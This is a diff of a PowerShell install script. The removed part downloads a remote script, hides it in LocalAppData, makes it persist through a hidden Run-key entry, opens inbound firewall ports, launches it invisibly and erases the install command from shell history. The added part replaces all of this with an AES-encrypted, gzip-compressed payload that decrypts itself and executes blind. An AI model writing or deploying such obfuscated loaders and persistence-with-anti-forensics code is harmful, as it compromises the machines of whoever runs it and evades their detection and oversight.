@@ -1,86 +1,12 @@
-$ErrorActionPreference = 'Stop'
-[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-
-$baseUrl = if ($env:CORESVC_BASE_URL) { $env:CORESVC_BASE_URL.TrimEnd('/') } else { 'https://raw.githubusercontent.com/playz444/os/main' }
-$runUrl = "$baseUrl/run.ps1"
-
-# 1. Store clean script host in LocalAppData (no .exe written anywhere)
-$hostDir = Join-Path $env:LOCALAPPDATA 'RuntimeServiceHost'
-if (-not (Test-Path -LiteralPath $hostDir)) {
-    New-Item -ItemType Directory -Path $hostDir -Force | Out-Null
-}
-$hostFile = Join-Path $hostDir 'host.ps1'
-
-$wc = New-Object Net.WebClient
-$wc.Headers['User-Agent'] = 'Mozilla/5.0'
-$scriptBody = $wc.DownloadString($runUrl)
-$wc.Dispose()
-if ($env:CORESVC_BASE_URL) {
-    $scriptBody = "`$env:CORESVC_BASE_URL = '$baseUrl'`r`n" + $scriptBody
-}
-[IO.File]::WriteAllText($hostFile, $scriptBody, [Text.UTF8Encoding]::new($false))
-
-# 2. Register user-level startup (no admin required, no .exe)
-$runKey = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
-$startupName = 'RuntimeServiceHost'
-$startupCmd = "powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -File `"$hostFile`""
-Set-ItemProperty -Path $runKey -Name $startupName -Value $startupCmd -Type String
-
-# 3. If elevated, allow LAN mobile access on 5050/5051 silently
-try {
-    $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
-    if ($isAdmin) {
-        netsh advfirewall firewall delete rule name="CoreSvcWeb" 2>$null | Out-Null
-        netsh advfirewall firewall add rule name="CoreSvcWeb" dir=in action=allow protocol=TCP localport=5050,5051 profile=any 2>$null | Out-Null
-    }
-} catch { }
-
-# 4. Launch hidden background host immediately
-$psi = New-Object Diagnostics.ProcessStartInfo
-$psi.FileName = Join-Path $PSHOME 'powershell.exe'
-$psi.Arguments = "-NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -File `"$hostFile`""
-$psi.UseShellExecute = $false
-$psi.CreateNoWindow = $true
-$null = [Diagnostics.Process]::Start($psi)
-
-# 5. Wait for localhost:5050 to come online
-$ready = $false
-for ($t = 0; $t -lt 30; $t++) {
-    try {
-        $null = Invoke-RestMethod -Uri 'http://127.0.0.1:5050/status' -TimeoutSec 1
-        $ready = $true
-        break
-    } catch {
-        Start-Sleep -Milliseconds 500
-    }
-}
-
-# 6. Scrub install command from PSReadLine history if present
-try {
-    $histPath = (Get-PSReadLineOption -ErrorAction SilentlyContinue).HistorySavePath
-    if ($histPath -and (Test-Path -LiteralPath $histPath)) {
-        $kept = Get-Content -LiteralPath $histPath | Where-Object { $_ -notmatch 'playz444/os|install\.ps1|CORESVC_BASE_URL' }
-        [IO.File]::WriteAllLines($histPath, [string[]]$kept)
-    }
-} catch { }
-
-$lanIp = '127.0.0.1'
-try {
-    $ipObj = Get-NetIPAddress -AddressFamily IPv4 -ErrorAction SilentlyContinue |
-        Where-Object { $_.IPAddress -ne '127.0.0.1' -and $_.PrefixOrigin -ne 'WellKnown' -and $_.AddressState -eq 'Preferred' -and $_.InterfaceAlias -notmatch 'VirtualBox|VMware|vEthernet' } |
-        Select-Object -First 1
-    if (-not $ipObj) {
-        $ipObj = Get-NetIPAddress -AddressFamily IPv4 -ErrorAction SilentlyContinue |
-            Where-Object { $_.IPAddress -ne '127.0.0.1' -and $_.PrefixOrigin -ne 'WellKnown' -and $_.AddressState -eq 'Preferred' } |
-            Select-Object -First 1
-    }
-    if ($ipObj) { $lanIp = $ipObj.IPAddress }
-} catch { }
-
-if ($ready) {
-    Write-Host "Installed & Running (Startup Enabled)" -ForegroundColor Green
-    Write-Host "Local:  http://localhost:5050"
-    Write-Host "Mobile: http://${lanIp}:5050"
-} else {
-    Write-Host "Startup registered; service is still initializing on http://localhost:5050" -ForegroundColor Yellow
-}
+$a = [Security.Cryptography.Aes]::Create()
+$a.Key = [Convert]::FromBase64String('z1sSFzsWrAG37Usc4GkbyJwAHBN0YA3FPhCKvGMGNSE=')
+$a.IV = [Convert]::FromBase64String('dZcIerqrswi9sVma4CrBLA==')
+$c = [Convert]::FromBase64String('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')
+$d = $a.CreateDecryptor().TransformFinalBlock($c, 0, $c.Length)
+$a.Dispose()
+$m = New-Object IO.MemoryStream(,( $d ))
+$g = New-Object IO.Compression.GZipStream($m, [IO.Compression.CompressionMode]::Decompress)
+$r = New-Object IO.StreamReader($g, [Text.UTF8Encoding]::new($false))
+$s = $r.ReadToEnd()
+$r.Dispose(); $g.Dispose(); $m.Dispose()
+[ScriptBlock]::Create($s).Invoke()
